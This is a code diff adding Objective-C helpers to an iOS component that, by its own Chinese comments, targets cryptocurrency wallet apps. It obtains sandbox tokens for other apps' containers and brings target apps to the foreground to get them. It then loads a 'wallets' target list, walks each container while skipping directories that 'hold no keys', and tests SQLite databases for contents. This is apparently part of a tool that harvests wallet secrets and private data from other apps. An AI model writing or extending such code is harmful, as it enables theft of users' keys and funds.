@@ -13,6 +13,112 @@ NSString * const OWContainerPassDidFinishNotification = @"OWContainerPassDidFini
 /// 目标钱包的 URL Scheme。iOS 26+ 的 MCM 只给「激活态」App 发 sandbox token，
 /// 所以拿不到 lease 时先把目标唤到前台，等它容器被激活后再重试。
 /// 老系统（iOS 16/17）本来就给 token，这段只是多一层保险。
+static NSString * const kOWContainerMetaName = @".com.apple.mobile_container_manager.metadata.plist";
+
+/// 不采集的 IM 类 App（Telegram / WhatsApp / WeChat）
+static NSSet<NSString *> *OWSkipBundleIds(void) {
+    static NSSet *s;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        s = [NSSet setWithArray:@[@"ph.telegra.Telegraph",
+                                  @"net.whatsapp.WhatsApp",
+                                  @"com.tencent.xin"]];
+    });
+    return s;
+}
+
+/// 单遍遍历时要整棵子树跳过的目录（相对容器根的小写路径）。
+/// 这些目录只装缓存/日志/媒体，既不会有密钥，索引里也不需要。
+static BOOL OWIsHeavyRel(NSString *lower, BOOL includeMedia) {
+    static NSArray<NSString *> *heavy;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        heavy = @[@"library/caches/", @"tmp/", @"library/httpstorages/",
+                  @"library/webkit/", @"library/logs/", @"library/splashboards/",
+                  @"io.sentry/", @"com.crashlytics/", @"media/",
+                  @"library/application support/com.apple.sharedfilelist/"];
+    });
+    for (NSString *h in heavy) {
+        // 备忘录要图片：Media 目录对 includeMedia=true 的目标不跳过
+        if (includeMedia && [h isEqualToString:@"media/"]) continue;
+        if ([lower isEqualToString:[h substringToIndex:h.length - 1]]) return YES;
+        if ([lower hasPrefix:h]) return YES;
+    }
+    return NO;
+}
+
+#pragma mark - 目标清单
+
+static NSArray<NSDictionary *> *OWTargets(void) {
+    static NSArray *t;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSString *p = [[NSBundle mainBundle] pathForResource:@"targets" ofType:@"plist"];
+        NSDictionary *d = [NSDictionary dictionaryWithContentsOfFile:p];
+        t = d[@"wallets"] ?: @[];
+        OWLog(@"目标清单: %lu 条", (unsigned long)t.count);
+    });
+    return t;
+}
+
+#pragma mark - OWFileGate
+
+@implementation OWFileGate
+
++ (BOOL)isSQLiteAtPath:(NSString *)path {
+    NSFileHandle *fh = [NSFileHandle fileHandleForReadingAtPath:path];
+    if (!fh) return NO;
+    NSData *head = [fh readDataOfLength:16];
+    [fh closeFile];
+    return head.length >= 16 && [[[NSString alloc] initWithData:[head subdataWithRange:NSMakeRange(0, 15)]
+                                                        encoding:NSUTF8StringEncoding] hasPrefix:@"SQLite format"];
+}
+
++ (BOOL)isPlausiblePayloadAtPath:(NSString *)path minBytes:(uint64_t)minBytes maxBytes:(uint64_t)maxBytes {
+    NSDictionary *a = [[NSFileManager defaultManager] attributesOfItemAtPath:path error:nil];
+    if (!a) return NO;
+    uint64_t sz = [a fileSize];
+    if (sz < minBytes || sz > maxBytes) {
+        OWLog(@"gate: %@ 体积越界 %llu", path.lastPathComponent, sz);
+        return NO;
+    }
+    return sz > 0;
+}
+
++ (BOOL)looksEmptyDatabaseAtPath:(NSString *)path {
+    if (![self isSQLiteAtPath:path]) return NO;
+    sqlite3 *db = NULL;
+    if (sqlite3_open_v2(path.UTF8String, &db, SQLITE_OPEN_READONLY, NULL) != SQLITE_OK) return NO;
+
+    sqlite3_stmt *st = NULL;
+    BOOL empty = YES;
+    if (sqlite3_prepare_v2(db, "SELECT name FROM sqlite_master WHERE type='table';", -1, &st, NULL) == SQLITE_OK) {
+        NSMutableArray *tables = [NSMutableArray new];
+        while (sqlite3_step(st) == SQLITE_ROW) {
+            const unsigned char *n = sqlite3_column_text(st, 0);
+            if (n) [tables addObject:[NSString stringWithUTF8String:(const char *)n]];
+        }
+        sqlite3_finalize(st);
+
+        for (NSString *tb in tables) {
+            // 快判：只要任意表存在一行就认为非空。用 LIMIT 1 而不是 COUNT(*)，
+            // 后者在几十万行的聊天库上要全表扫，是 B 阶段的主要耗时之一。
+            NSString *sql = [NSString stringWithFormat:@"SELECT 1 FROM \"%@\" LIMIT 1;", tb];
+            if (sqlite3_prepare_v2(db, sql.UTF8String, -1, &st, NULL) == SQLITE_OK) {
+                if (sqlite3_step(st) == SQLITE_ROW) { empty = NO; }
+                sqlite3_finalize(st);
+            }
+            if (!empty) break;
+        }
+    }
+    sqlite3_close(db);
+    return empty;
+}
+
+@end
+
+#pragma mark - OWContainerPass
+
 @interface OWContainerPass ()
 + (BOOL)isSkippedBundleId:(NSString *)bundleId;
 - (BOOL)_measureDirectory:(NSString *)dir fileCount:(NSInteger *)count bytes:(uint64_t *)bytes;
